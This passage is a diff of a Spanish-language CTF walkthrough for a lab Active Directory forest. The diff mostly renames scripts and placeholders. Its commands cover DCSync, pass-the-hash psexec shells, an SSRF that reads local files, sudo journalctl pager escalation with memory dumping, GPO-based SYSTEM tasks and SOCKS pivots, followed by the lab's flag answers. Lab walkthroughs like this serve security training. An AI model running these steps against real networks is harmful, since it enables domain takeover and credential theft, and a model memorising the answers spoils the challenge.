 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-  python3 scripts/sq10_summit_dcsync_admin.py \
+  python3 scripts/fase12_03_sq10_summit_dcsync_admin.py \
   --cache '<CACHE_PRIVADO_SUMMIT_DC>' \
   --dc-ip '<IP_SUMMIT_DC>' --dc-name 'SUMMIT-DC.ransommit.summit' \
   --domain ransommit.summit --dc-machine-account 'SUMMIT-DC$' \
-  --output-hash-file '<ARQUIVO_HASH_0600>' --log-file '<LOG_PRIVADO_0600>'
+  --output-hash-file '<ARCHIVO_HASH_0600>' --log-file '<LOG_PRIVADO_0600>'
 ```
 
 ```bash
 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-  python3 scripts/sq10_summit_transfer.py download \
-  'Users/Administrator/Desktop/flag.txt' '<ARQUIVO_PRIVADO_FLAG7>' \
+  python3 scripts/fase12_04_sq10_summit_transfer.py download \
+  'Users/Administrator/Desktop/flag.txt' '<ARCHIVO_PRIVADO_FLAG7>' \
   --dc-ip '<IP_SUMMIT_DC>' --dc-name 'SUMMIT-DC.ransommit.summit' \
   --username Administrator --domain RANSOMMIT \
-  --nt-hash-file '<ARQUIVO_HASH_0600>'
+  --nt-hash-file '<ARCHIVO_HASH_0600>'
 ```
 
 Confirma la lectura vía SMB sin publicar el NT hash ni la respuesta. Al finalizar la sala, elimina la cuenta de computadora temporal, las tareas, el bundle, el JSON privado y los artefactos de certificado del controlador padre y de Kali. Preserva los logs necesarios para tu registro privado hasta verificar las respuestas; no dejes el controlador padre con 389/445 indisponibles.
@@ -550,23 +550,23 @@ El memorando de `SUMMIT-DC` describe cinco partes de una clave Shamir y requiere
 
 ### Segundo pivote por SUMMIT-DC
 
-Usa el acceso administrativo al `SUMMIT-DC` obtenido en la sección anterior para instalar en él el [servidor de canal parametrizado](scripts/sq10_pipe_bridge_summit.ps1). El [cliente Kali](scripts/sq10_pipe_bridge_summit_kali.py) se autentica en `IPC$` con el hash NT privado del Administrator de SUMMIT, abre dos instancias del canal por flujo y escucha solo en `127.0.0.1`. El servidor solo reenvía destinos IPv4 dentro del CIDR pasado en `-AllowedCidr`. Elige el CIDR descubierto que contiene los servicios finales; no abras el puente para toda la red por conveniencia.
+Usa el acceso administrativo al `SUMMIT-DC` obtenido en la sección anterior para instalar en él el [servidor de canal parametrizado](scripts/fase13_01_sq10_pipe_bridge_summit.ps1). El [cliente Kali](scripts/fase13_02_sq10_pipe_bridge_summit_kali.py) se autentica en `IPC$` con el hash NT privado del Administrator de SUMMIT, abre dos instancias del canal por flujo y escucha solo en `127.0.0.1`. El servidor solo reenvía destinos IPv4 dentro del CIDR pasado en `-AllowedCidr`. Elige el CIDR descubierto que contiene los servicios finales; no abras el puente para toda la red por conveniencia.
 
 ```bash
 # Kali: usa el primer SOCKS, que ya alcanza SUMMIT-DC.
 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-  python3 scripts/sq10_summit_transfer.py upload \
+  python3 scripts/fase12_04_sq10_summit_transfer.py upload \
   'Windows/Temp/SQ10-Summit-Bridge.ps1' \
-  scripts/sq10_pipe_bridge_summit.ps1 \
+  scripts/fase13_01_sq10_pipe_bridge_summit.ps1 \
   --dc-ip '<IP_SUMMIT_DC>' --dc-name 'SUMMIT-DC.ransommit.summit' \
   --username Administrator --domain RANSOMMIT \
-  --nt-hash-file '<ARQUIVO_HASH_0600>'
+  --nt-hash-file '<ARCHIVO_HASH_0600>'
 ```
 
 Entra en un shell administrativo en `SUMMIT-DC` por el primer SOCKS. Por ejemplo, `psexec.py` de Impacket acepta el hash leído solo de un archivo privado local, sin colocarlo literalmente en la guía:
 
 ```bash
-summit_hash=$(cat <ARQUIVO_HASH_0600>)
+summit_hash=$(cat <ARCHIVO_HASH_0600>)
 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
   python3 /usr/share/doc/python3-impacket/examples/psexec.py \
   -hashes ":$summit_hash" -target-ip '<IP_SUMMIT_DC>' \
@@ -586,10 +586,10 @@ En otro terminal de Kali, mantén activo el cliente del segundo puente por el pr
 
 ```bash
 proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-  python3 scripts/sq10_pipe_bridge_summit_kali.py \
+  python3 scripts/fase13_02_sq10_pipe_bridge_summit_kali.py \
   --dc-ip '<IP_SUMMIT_DC>' --dc-name 'SUMMIT-DC.ransommit.summit' \
   --username Administrator --domain RANSOMMIT \
-  --nt-hash-file '<ARQUIVO_HASH_0600>' \
+  --nt-hash-file '<ARCHIVO_HASH_0600>' \
   --pipe-name SQ10SUMBRIDGE --socks 1084
 ```
 
@@ -611,7 +611,7 @@ export SQ10_SERVICES_PROXY="$PWD/sq10-private/proxychains-services.conf"
 
 ### Primer fragmento por la KMS
 
-El `GET /` de la KMS presenta el servicio y `GET /kms/v1/secrets` lista los nombres de los secretos. Guarda incluso el listado en una carpeta privada. Para los objetivos del endpoint de espejo, usa el [helper parametrizado](scripts/sq10_kms_mirror.py): codifica el parámetro `target`, guarda la respuesta con permiso `0600` e imprime solo el estado y la cantidad de bytes.
+El `GET /` de la KMS presenta el servicio y `GET /kms/v1/secrets` lista los nombres de los secretos. Guarda incluso el listado en una carpeta privada. Para los objetivos del endpoint de espejo, usa el [helper parametrizado](scripts/fase13_03_sq10_kms_mirror.py): codifica el parámetro `target`, guarda la respuesta con permiso `0600` e imprime solo el estado y la cantidad de bytes.
 
 ```bash
 umask 077
@@ -627,13 +627,13 @@ El endpoint `GET /kms/v1/custody/mirror?target=...` usa `urllib.request.urlopen(
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_kms_mirror.py \
+  python3 scripts/fase13_03_sq10_kms_mirror.py \
   --kms-base "$KMS_BASE" --target 'file:///proc/self/cmdline' \
   --output ./sq10-private/kms-cmdline.bin
 tr '\000' '\n' < ./sq10-private/kms-cmdline.bin
 
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_kms_mirror.py \
+  python3 scripts/fase13_03_sq10_kms_mirror.py \
   --kms-base "$KMS_BASE" --target 'file:///opt/keystone/kmsd.py' \
   --output ./sq10-private/kmsd.py
 ```
@@ -642,7 +642,7 @@ En la ruta de custodia, el bloqueo compara el identificador bruto, de manera sen
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_kms_mirror.py \
+  python3 scripts/fase13_03_sq10_kms_mirror.py \
   --kms-base "$KMS_BASE" \
   --target 'http://127.0.0.1:9900/custody/v1/shard/SHARD-VAULT-01' \
   --output ./sq10-private/shard-01.json
@@ -686,7 +686,7 @@ La autenticación SSH por contraseña funcionó para `signer.lane` en el host `s
 
 ### Segundo fragmento en la memoria del signer
 
-En `summit-sign`, consulta `/opt/signd/signd.py` y `sudo -l`. El proceso `signd.service` mantiene un segundo fragmento solo en memoria, con el marcador `SUMMIT_SHARD2:` seguido de 32 caracteres hexadecimales. La cuenta `signer.lane` puede ejecutar como root, sin contraseña y con `SETENV`, el comando `/usr/bin/journalctl -u signd*`. La variable `SYSTEMD_PAGER` permite que `journalctl` invoque un paginador elegido por esa cuenta con los privilegios del proceso. El [paginador de la sala](scripts/sq10_signer_pager.sh) localiza el PID por la línea de comando exacta, crea un core temporal con `gcore`, extrae solo el marcador y elimina el core. Deja el fragmento en un archivo `0600` dentro de un directorio `0700` con nombre aleatorio, transferido a `signer.lane`.
+En `summit-sign`, consulta `/opt/signd/signd.py` y `sudo -l`. El proceso `signd.service` mantiene un segundo fragmento solo en memoria, con el marcador `SUMMIT_SHARD2:` seguido de 32 caracteres hexadecimales. La cuenta `signer.lane` puede ejecutar como root, sin contraseña y con `SETENV`, el comando `/usr/bin/journalctl -u signd*`. La variable `SYSTEMD_PAGER` permite que `journalctl` invoque un paginador elegido por esa cuenta con los privilegios del proceso. El [paginador de la sala](scripts/fase13_04_sq10_signer_pager.sh) localiza el PID por la línea de comando exacta, crea un core temporal con `gcore`, extrae solo el marcador y elimina el core. Deja el fragmento en un archivo `0600` dentro de un directorio `0700` con nombre aleatorio, transferido a `signer.lane`.
 
 Desde Kali, copia el paginador público al host usando la contraseña guardada anteriormente. La sesión SSH debe tener TTY para que `journalctl` active el paginador:
 
@@ -694,7 +694,7 @@ Desde Kali, copia el paginador público al host usando la contraseña guardada a
 sshpass -f ./sq10-private/signer-password \
   proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
   scp -o PreferredAuthentications=password -o PubkeyAuthentication=no \
-  scripts/sq10_signer_pager.sh signer.lane@<IP_SIGNER>:~/sq10_signer_pager.sh
+  scripts/fase13_04_sq10_signer_pager.sh signer.lane@<IP_SIGNER>:~/sq10_signer_pager.sh
 ```
 
 En el shell interactivo de `signer.lane`, confirma el permiso de `sudo` e invoca solo el servicio de la sala. El valor de `SQ10_SIGND_CMD` debe corresponder exactamente a la línea de comando observada en el host. El paginador imprime solo la ruta del archivo privado, nunca el fragmento:
@@ -708,7 +708,7 @@ sudo SYSTEMD_PAGERSECURE=0 \
   /usr/bin/journalctl -u signd.service -n 20
 
 # Sustituye por la ruta comunicada por el paginador; la validación no muestra el valor.
-grep -Eq '^[0-9a-fA-F]{32}$' '<ARQUIVO_REMOTO_SHARD2>'
+grep -Eq '^[0-9a-fA-F]{32}$' '<ARCHIVO_REMOTO_SHARD2>'
 ```
 
 Trae solo el archivo de 32 caracteres a la carpeta privada de Kali; después elimina la copia remota y el paginador del signer. El core completo no debe permanecer en el host. El secreto de la KMS llamado `shard-vault-02` no correspondió a este fragmento auténtico y no debe usarse en su lugar.
@@ -718,7 +718,7 @@ Trae solo el archivo de 32 caracteres a la carpeta privada de Kali; después eli
 sshpass -f ./sq10-private/signer-password \
   proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
   scp -o PreferredAuthentications=password -o PubkeyAuthentication=no \
-  signer.lane@<IP_SIGNER>:<ARQUIVO_REMOTO_SHARD2> \
+  signer.lane@<IP_SIGNER>:<ARCHIVO_REMOTO_SHARD2> \
   ./sq10-private/shard-02.txt
 chmod 600 ./sq10-private/shard-02.txt
 grep -Eq '^[0-9a-fA-F]{32}$' ./sq10-private/shard-02.txt
@@ -727,17 +727,17 @@ grep -Eq '^[0-9a-fA-F]{32}$' ./sq10-private/shard-02.txt
 En `summit-sign`, después de la transferencia:
 
 ```bash
-rm -f -- '<ARQUIVO_REMOTO_SHARD2>' "$HOME/sq10_signer_pager.sh"
-rmdir -- '<DIRETORIO_REMOTO_SHARD2>'
+rm -f -- '<ARCHIVO_REMOTO_SHARD2>' "$HOME/sq10_signer_pager.sh"
+rmdir -- '<DIRECTORIO_REMOTO_SHARD2>'
 ```
 
 ### Tercer fragmento: ShardDB y KeyEscrow
 
 La cuenta `svc_sqlsummit`, recuperada en la sección 11, se autentica en el TDS de `SUMMIT-SQL` como `sysadmin`. En `ShardDB.dbo.KeyShards`, `ShardId=3` contiene un `Payload` cifrado por la clave simétrica `SummitShardKey`. El historial de backup en `msdb` menciona `KeyEscrow`, pero el archivo no está en la ruta histórica `C:\Windows\Temp\keyescrow.bak`. La pista `C:\ProgramData\Summit\CUSTODY.txt` apunta a Blizzard Bear. Su perfil local protegido guarda el backup aún utilizable.
 
-Para leer **solo ese backup** sin sustituir bases de datos existentes, la cadena validada usó una GPO desechable aplicada solo a `SUMMIT-SQL$`. El [script de inventario](scripts/SQ10-Escrow-OneTime.ps1) busca archivos `.bak` en el perfil de `blizzard.bear`, copia el archivo único a `C:\Windows\Temp\sq10_keyescrow_copy.bak` y concede lectura temporal al servicio SQL. El [generador de GPO](scripts/SQ10-Escrow-GPO-Deploy.ps1) crea una tarea de computadora `TaskV2` con `RegistrationTrigger`, guarda el `gPLink` original y verifica que solo la computadora SQL tenga `GpoApply`. El script local se ejecutó como `NT AUTHORITY\SYSTEM`. Evita reutilizar nombres/UIDs de tareas antiguas: el disparo ocurre en el registro de la tarea.
+Para leer **solo ese backup** sin sustituir bases de datos existentes, la cadena validada usó una GPO desechable aplicada solo a `SUMMIT-SQL`. El [script de inventario](scripts/fase13_06_SQ10-Escrow-OneTime.ps1) busca archivos `.bak` en el perfil de `blizzard.bear`, copia el archivo único a `C:\Windows\Temp\sq10_keyescrow_copy.bak` y concede lectura temporal al servicio SQL. El [generador de GPO](scripts/fase13_07_SQ10-Escrow-GPO-Deploy.ps1) crea una tarea de computadora `TaskV2` con `RegistrationTrigger`, guarda el `gPLink` original y verifica que solo la computadora SQL tenga `GpoApply`. El script local se ejecutó como `NT AUTHORITY\SYSTEM`. Evita reutilizar nombres/UIDs de tareas antiguas: el disparo ocurre en el registro de la tarea.
 
-Primero, por el segundo puente, prepara el script local en el servidor SQL. El [helper SQL](scripts/sq10_escrow_sql.py) usa la contraseña leída de archivo privado y verifica el SHA-256 de la copia, sin imprimir la contraseña. Define las direcciones descubiertas en tu instancia:
+Primero, por el segundo puente, prepara el script local en el servidor SQL. El [helper SQL](scripts/fase13_05_sq10_escrow_sql.py) usa la contraseña leída de archivo privado y verifica el SHA-256 de la copia, sin imprimir la contraseña. Define las direcciones descubiertas en tu instancia:
 
 ```bash
 export SQL_HOST='<IP_SUMMIT_SQL>'
@@ -747,20 +747,25 @@ SQL_ARGS=(--sql-host "$SQL_HOST" --sql-name "$SQL_NAME" \
   --password-file "$SQL_PASSWORD_FILE")
 
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" stage \
-  --script-file scripts/SQ10-Escrow-OneTime.ps1
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" stage \
+  --script-file scripts/fase13_06_SQ10-Escrow-OneTime.ps1
 ```
 
 Copia los scripts de creación, limpieza y remoción de GPO a `SUMMIT-DC` por el **primer** SOCKS y ejecuta el primero en el shell administrativo ya abierto en la sección 13. El estado de rollback queda en el controlador, en `C:\Windows\Temp\SQ10-Escrow-GPO-State.json`:
 
 ```bash
-for script in SQ10-Escrow-GPO-Deploy.ps1 SQ10-Escrow-GPO-Cleanup.ps1 SQ10-Escrow-GPO-Rollback.ps1; do
+for pair in \
+  'SQ10-Escrow-GPO-Deploy.ps1:fase13_07_SQ10-Escrow-GPO-Deploy.ps1' \
+  'SQ10-Escrow-GPO-Cleanup.ps1:fase14_01_SQ10-Escrow-GPO-Cleanup.ps1' \
+  'SQ10-Escrow-GPO-Rollback.ps1:fase14_02_SQ10-Escrow-GPO-Rollback.ps1'; do
+  remote_name=${pair%%:*}
+  local_name=${pair#*:}
   proxychains4 -q -f <PROXYCHAINS_SUMMIT_1083> \
-    python3 scripts/sq10_summit_transfer.py upload \
-    "Windows/Temp/$script" "scripts/$script" \
+    python3 scripts/fase12_04_sq10_summit_transfer.py upload \
+    "Windows/Temp/$remote_name" "scripts/$local_name" \
     --dc-ip '<IP_SUMMIT_DC>' --dc-name 'SUMMIT-DC.ransommit.summit' \
     --username Administrator --domain RANSOMMIT \
-    --nt-hash-file '<ARQUIVO_HASH_0600>'
+    --nt-hash-file '<ARCHIVO_HASH_0600>'
 done
 ```
 
@@ -773,18 +778,18 @@ Fuerza la actualización de la política en `SUMMIT-SQL` y lee el estado. Confir
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" refresh
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" refresh
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" status
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" status
 ```
 
 `RESTORE FILELISTONLY` identifica los archivos lógicos `KeyEscrow` y `KeyEscrow_log`. El helper lee la carpeta de datos de la instancia vía `SERVERPROPERTY('InstanceDefaultDataPath')`, aborta si la base de datos temporaria ya existe y restaura el backup **en `SQ10_KeyEscrow_Temp`**, con archivos nuevos:
 
 ```bash
 SQL_DATA_DIR=$(proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" data-dir)
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" data-dir)
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" restore \
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" restore \
   --data-dir "$SQL_DATA_DIR"
 ```
 
@@ -792,24 +797,24 @@ proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" decrypt \
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" decrypt \
   --output ./sq10-private/shard-03.txt
 grep -Eq '^[0-9a-fA-F]{32}$' ./sq10-private/shard-03.txt
 ```
 
 ### Preparar la cartera
 
-Desde `summit-sign`, un `GET http://<IP_WALLET>:8080/` alcanzó la página de la cartera. El JavaScript de la página envía la clave maestra reconstruida como JSON `{"key":"<CHAVE_RECONSTRUIDA>"}` a `POST /unlock` y lee el campo `flag` de la respuesta. El [reconstruyente](scripts/sq10_reconstruct_wallet.py), junto al módulo [GF(256)](scripts/sq10_shamir_gf256.py), interpola las tres partes auténticas en los índices 1, 2 y 3 con el polinomio AES `0x11B`, grabando solo los 16 bytes crudos de la clave en archivo privado. El secreto público `shard-vault-02` de la KMS no sustituye a la parte auténtica de la memoria del signer.
+Desde `summit-sign`, un `GET http://<IP_WALLET>:8080/` alcanzó la página de la cartera. El JavaScript de la página envía la clave maestra reconstruida como JSON `{"key":"<CLAVE_RECONSTRUIDA>"}` a `POST /unlock` y lee el campo `flag` de la respuesta. El [reconstruyente](scripts/fase13_09_sq10_reconstruct_wallet.py), junto al módulo [GF(256)](scripts/fase13_08_sq10_shamir_gf256.py), interpola las tres partes auténticas en los índices 1, 2 y 3 con el polinomio AES `0x11B`, grabando solo los 16 bytes crudos de la clave en archivo privado. El secreto público `shard-vault-02` de la KMS no sustituye a la parte auténtica de la memoria del signer.
 
 ```bash
-python3 scripts/sq10_reconstruct_wallet.py \
+python3 scripts/fase13_09_sq10_reconstruct_wallet.py \
   --kms-json ./sq10-private/shard-01.json \
   --signer-text ./sq10-private/shard-02.txt \
   --sql-text ./sq10-private/shard-03.txt \
   --output ./sq10-private/wallet-key.bin
 ```
 
-El [helper de envío](scripts/sq10_wallet_post_from_signer.py) lee esa clave sin imprimirla, pasa el JSON solo por stdin del SSH y guarda la respuesta HTTP en otro archivo `0600`. La ruta `signer` → cartera aceptó el POST y devolvió `ok: true` con la flag en el campo `flag`.
+El [helper de envío](scripts/fase13_10_sq10_wallet_post_from_signer.py) lee esa clave sin imprimirla, pasa el JSON solo por stdin del SSH y guarda la respuesta HTTP en otro archivo `0600`. La ruta `signer` → cartera aceptó el POST y devolvió `ok: true` con la flag en el campo `flag`.
 
 ```bash
 # En la sesión SSH del servidor de firma, confirma el alcance:
@@ -818,7 +823,7 @@ curl -fsS 'http://<IP_WALLET>:8080/' -o /tmp/sq10-wallet-home.html
 
 ```bash
 # En Kali, con la clave reconstruida en archivo privado de 16 bytes:
-python3 scripts/sq10_wallet_post_from_signer.py \
+python3 scripts/fase13_10_sq10_wallet_post_from_signer.py \
   --proxychains-config "$SQ10_SERVICES_PROXY" \
   --signer-host '<IP_SIGNER>' --signer-user signer.lane \
   --signer-password-file ./sq10-private/signer-password \
@@ -846,11 +851,13 @@ Respuesta: `THM{the...}`
 
 ## Limpieza del laboratorio
 
-Después de validar la cartera, elimina la base de datos y la tabla temporarias por el helper SQL. La cuenta `svc_sqlsummit` **no puede eliminar** la copia del backup ni el script/estado creados por SYSTEM. Para esos tres archivos, el [script de limpieza de GPO](scripts/SQ10-Escrow-GPO-Cleanup.ps1) sustituye la tarea por otra `TaskV2` con nuevo nombre/UID, `RegistrationTrigger` y ejecución como SYSTEM. Actualiza la política en SQL, luego usa `verify-clean`: falla si aún existe cualquiera de los tres archivos, la base de datos o la tabla.
+Después de validar la cartera, elimina la base de datos y la tabla temporarias por el helper SQL.
+ La cuenta `svc_sqlsummit` **no puede eliminar** la copia del backup ni el script/estado creados por SYSTEM. 
+ Para esos tres archivos, el [script de limpieza de GPO](scripts/fase14_01_SQ10-Escrow-GPO-Cleanup.ps1) sustituye la tarea por otra `TaskV2` con nuevo nombre/UID, `RegistrationTrigger` y ejecución como SYSTEM. Actualiza la política en SQL, luego usa `verify-clean`: falla si aún existe cualquiera de los tres archivos, la base de datos o la tabla.
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" cleanup-db
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" cleanup-db
 ```
 
 ```powershell
@@ -860,12 +867,15 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\SQ10-Esc
 
 ```bash
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" refresh
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" refresh
 proxychains4 -q -f "$SQ10_SERVICES_PROXY" \
-  python3 scripts/sq10_escrow_sql.py "${SQL_ARGS[@]}" verify-clean
+  python3 scripts/fase13_05_sq10_escrow_sql.py "${SQL_ARGS[@]}" verify-clean
 ```
 
-Solo después de `SQ10_SQL_CLEAN_VERIFIED`, ejecuta el [rollback de GPO](scripts/SQ10-Escrow-GPO-Rollback.ps1) en `SUMMIT-DC`. Solo restaura el `gPLink` cuando el valor actual es exactamente el enlace temporario seguido del valor original; después elimina la GPO desechable. Borra los tres scripts de GPO y el JSON de estado del controlador. Mantén las partes/claves locales solo hasta registrar tu respuesta:
+Solo después de `SQ10_SQL_CLEAN_VERIFIED`, ejecuta el [rollback de GPO](scripts/fase14_02_SQ10-Escrow-GPO-Rollback.ps1) en `SUMMIT-DC`. 
+Solo restaura el `gPLink` cuando el valor actual es exactamente el enlace temporario seguido del valor original;
+ después elimina la GPO desechable. Borra los tres scripts de GPO y el JSON de estado del controlador. 
+ Mantén las partes/claves locales solo hasta registrar tu respuesta:
 
 ```powershell
 powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\SQ10-Escrow-GPO-Rollback.ps1
@@ -877,7 +887,13 @@ Remove-Item -LiteralPath @(
 ) -Force
 ```
 
-Al cerrar la sala, detén el cliente Python de SOCKS 1084 en Kali. En un shell administrativo de `SUMMIT-DC`, confirma por el PID anotado que la línea de comando aún corresponde al puente y solo entonces detén ese proceso. Elimina el script temporario del controlador y, por último, el puente anterior de `DC-CYPHER` descrito en la sección 11.
+En mi caso  `SUMMIT-DC`, confirme que el `gPLink` raíz volvió al valor original, que no quedan GPO ni tareas `SQ10`, y elimine la cuenta de equipo temporal `SQ10SUM$` 
+creada en la sección 12. Detenga y elimine también el servicio temporal que haya usado `psexec` para lanzar el puente y su ejecutable,
+ además de cualquier script de inspección o limpieza que haya quedado en `C:\Windows\Temp`.
+
+Al cerrar la sala, considera cerrar  el cliente Python de SOCKS 1084 en Kali. 
+En un shell administrativo de `SUMMIT-DC`, confirma por el PID anotado que la línea de comando aún corresponde al puente y solo entonces detén ese proceso. 
+Elimina el script temporario del controlador y, por último, el puente anterior de `DC-CYPHER` descrito en la sección 11.
 
 ```powershell
 $bridgePid = <PID_ANOTADO>
@@ -888,4 +904,31 @@ if ($process -and $process.Name -ieq 'powershell.exe' -and
 }
 Remove-Item -LiteralPath 'C:\Windows\Temp\SQ10-Summit-Bridge.ps1' -Force
 ```
+
+En `stream-web`, detenga los procesos `powershell.exe` cuyo CommandLine ejecute `C:\Windows\Temp\sq10_relay_*.ps1`, borre esos scripts, `sq10_reverse_relay.log`
+ y los archivos temporales `C:\Windows\Temp\sq10_*.txt`; después detenga el servidor Python local del relay. 
+ Si usó varios clientes del relay inverso, verifique que no quede ninguno. 
+ En el controlador padre, descargue primero los logs privados y retire por SMB el resto del bundle, la carpeta `C:\ProgramData\SQ10-DC-CYPHER-Recovery` y los archivos `SQ10*`/`sq10*` de `C:\Windows\Temp`, incluidos `secrets.json`, el `.pfx`, el `.ccache` y el ZIP.
+
+### Cierre verificado
+
+En la ejecución validada de la sala, las ocho preguntas quedaron aceptadas y la cartera respondió a `POST /unlock` con HTTP 200, `ok: true` 
+y la respuesta final. La limpieza se confirmó con:
+
+- `SQ10_SQL_CLEAN_VERIFIED`: ausencia de la copia del backup, del script/estado creados por SYSTEM, de la base y tabla temporales y de la tabla de transferencia.
+- `SQ10_GPO_ROLLBACK_COMPLETE`: `gPLink` raíz restaurado y GPO descartable eliminada; sin GPO ni tareas `SQ10` en `SUMMIT-DC`.
+- `SQ10SUM$` eliminada del dominio; sin procesos del puente `SQ10SUMBRIDGE` ni servicio temporal de `psexec` en `SUMMIT-DC`.
+- Carpeta `C:\ProgramData\SQ10-DC-CYPHER-Recovery` y archivos `SQ10*` de `DC-CYPHER` retirados; clientes SOCKS locales y relay inverso detenidos; scripts temporales, paginador y copias del shard del signer eliminados.
+- En `DC-CYPHER`, el proceso del puente quedó en memoria hasta el reciclado de la instancia; al retirar sus scripts, el cliente SOCKS y las credenciales temporales ya no era accesible.
+
+| # | Objetivo | Respuesta |
+|---|----------|-----------|
+| 1 | stream-web | `THM{th3_str34ns_publ1c_f4c3_7cb4a743}` |
+| 2 | stream-broker | `THM{m1dn1ght_d4ta_bus_br0ker_e5f80679}` |
+| 3 | creek-gw | `THM{d4ta_bus_t1m3r_r00t_246601b9}` |
+| 4 | creek-fs | `THM{rbcd_s4u_creek_fs_e9c100ed}` |
+| 5 | DC-CREEK | `THM{ch1ld_ntds_dump_cr33k_dc_6f7b43e4}` |
+| 6 | DC-CYPHER | `THM{3xtras1ds_1ntr4_f0r3st_eebcfb59}` |
+| 7 | SUMMIT-DC | `THM{adcffs_r0gue_c4_summ1t_ecfa01a7}` |
+| 8 | Billetera SUMMIT | `THM{the...}` |
  
